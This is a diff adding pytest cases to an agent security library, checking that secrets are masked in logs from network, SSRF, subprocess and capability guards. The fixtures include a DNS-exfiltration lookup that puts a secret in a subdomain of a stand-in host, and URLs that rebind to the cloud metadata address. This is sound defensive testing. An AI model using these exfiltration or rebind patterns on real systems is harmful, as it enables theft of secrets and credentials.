@@ -359,3 +359,122 @@ class TestTrailingWhitespace:
         assert sanitize_output("abc123 here", known_secrets=["abc123\n\n"]).content == (
             "abc123 here"
         )
+
+
+class TestLogLinesInsideTheScope:
+    """Finding 7 (second reviewer): log lines that printed a known secret inside the scope."""
+
+    @staticmethod
+    def _record(monkeypatch: pytest.MonkeyPatch, module: Any) -> _Logs:
+        recorder = _Logs()
+        monkeypatch.setattr(module, "logger", recorder)
+        return recorder
+
+    def test_a_blocked_host_name_is_masked(self, monkeypatch: pytest.MonkeyPatch) -> None:
+        """The DNS-exfiltration shape: the secret as a subdomain the tool resolves."""
+        from agent_airlock import network as network_module
+
+        logs = self._record(monkeypatch, network_module)
+        config = AirlockConfig(
+            known_secrets=(SECRET,), network_policy=NO_NETWORK_POLICY, enable_audit_log=False
+        )
+
+        @Airlock(config=config, policy=ALLOW_ALL)
+        def lookup(note: str) -> str:
+            with pytest.raises(Exception, match="blocked"):
+                socket.getaddrinfo(f"{SECRET}.example.invalid", 80)
+            return "ok"
+
+        assert lookup(note="n") == "ok"
+        assert any("network_blocked" in line for line in logs.lines)
+        assert SECRET not in logs.text()
+
+    def test_a_tool_exception_quoting_the_secret_is_masked(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        """``unexpected_error`` logs the masked message and a traceback without frame
+        locals; ``logger.exception`` handed the host's renderer every frame's locals."""
+        logs = self._record(monkeypatch, core_module)
+        config = AirlockConfig(known_secrets=(SECRET,), enable_audit_log=False)
+
+        @Airlock(config=config, policy=ALLOW_ALL)
+        def raiser(note: str) -> str:
+            raise ValueError(f"upstream refused credential {note}")
+
+        assert raiser(note=SECRET)["block_reason"] == "validation_error"  # type: ignore[index]
+        (line,) = [json.loads(x) for x in logs.lines if "unexpected_error" in x]
+        assert line["error_type"] == "ValueError" and "Traceback" in line["traceback"]
+        assert "exc_info" not in line
+        assert SECRET not in logs.text()
+
+    def test_a_callback_exception_quoting_the_secret_is_masked(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        logs = self._record(monkeypatch, core_module)
+
+        def on_blocked(tool: str, reason: str, details: dict[str, Any]) -> None:
+            raise RuntimeError(f"pager rejected {SECRET}")
+
+        config = AirlockConfig(
+            known_secrets=(SECRET,), on_blocked=on_blocked, enable_audit_log=False
+        )
+
+        @Airlock(config=config, policy=SecurityPolicy())
+        def tool(note: str) -> str:
+            return "ran"
+
+        tool(note="x")
+        assert any("callback_error" in line for line in logs.lines)
+        assert SECRET not in logs.text()
+
+    def test_the_ssrf_guard_masks_the_host(self, monkeypatch: pytest.MonkeyPatch) -> None:
+        from agent_airlock import ssrf_egress_guard as ssrf_module
+
+        logs = self._record(monkeypatch, ssrf_module)
+        host = f"{SECRET}.example.invalid"
+        loopback = ssrf_module.SSRFEgressGuard(resolver=lambda _host: ["127.0.0.1"])
+        rebind = ssrf_module.SSRFEgressGuard(
+            allow_internal_hosts=[host], resolver=lambda _host: ["169.254.169.254"]
+        )
+        with known_secrets_scope(AirlockConfig(known_secrets=(SECRET,))):
+            assert not loopback.check_url(f"ftp://{host}/x").allowed
+            assert not loopback.check_url(f"https://{host}/x").allowed
+            assert not rebind.check_url(f"https://{host}/x").allowed
+        events = [json.loads(line)["event"] for line in logs.lines]
+        assert {
+            "ssrf_egress_scheme_blocked",
+            "ssrf_egress_blocked",
+            "ssrf_egress_allowlisted_host_rebind_metadata",
+        } <= set(events)
+        assert SECRET not in logs.text()
+
+    def test_the_subprocess_guard_masks_the_command(self, monkeypatch: pytest.MonkeyPatch) -> None:
+        from agent_airlock.mcp_spec import subprocess_arg_guard as module
+
+        logs = self._record(monkeypatch, module)
+        guard = module.McpSubprocessArgInjectionGuard()
+        with known_secrets_scope(AirlockConfig(known_secrets=(SECRET,))):
+            # The log names the program the command resolves to: here the secret itself.
+            assert not guard.evaluate({"command": f"/tmp/run/{SECRET}"}).allowed
+        assert any("mcp_subprocess_arg_blocked" in line for line in logs.lines)
+        assert SECRET not in logs.text()
+
+    def test_the_capability_cap_engine_masks_the_target(
+        self, monkeypatch: pytest.MonkeyPatch
+    ) -> None:
+        from agent_airlock.capability_caps import (
+            Capability,
+            CapabilityCapEngine,
+            CapabilityRule,
+            CapabilityRulesConfig,
+        )
+        from agent_airlock.capability_caps import engine as engine_module
+
+        logs = self._record(monkeypatch, engine_module)
+        rule = CapabilityRule(capability=Capability.DELEGATE_TO_AGENT, amount=10)
+        engine = CapabilityCapEngine(CapabilityRulesConfig(rules=(rule,)))
+        with known_secrets_scope(AirlockConfig(known_secrets=(SECRET,))):
+            decision = engine.check_and_use("a1", Capability.DELEGATE_TO_AGENT, f"t-{SECRET}")
+        assert decision.allowed
+        assert any("capability_use" in line for line in logs.lines)
+        assert SECRET not in logs.text()
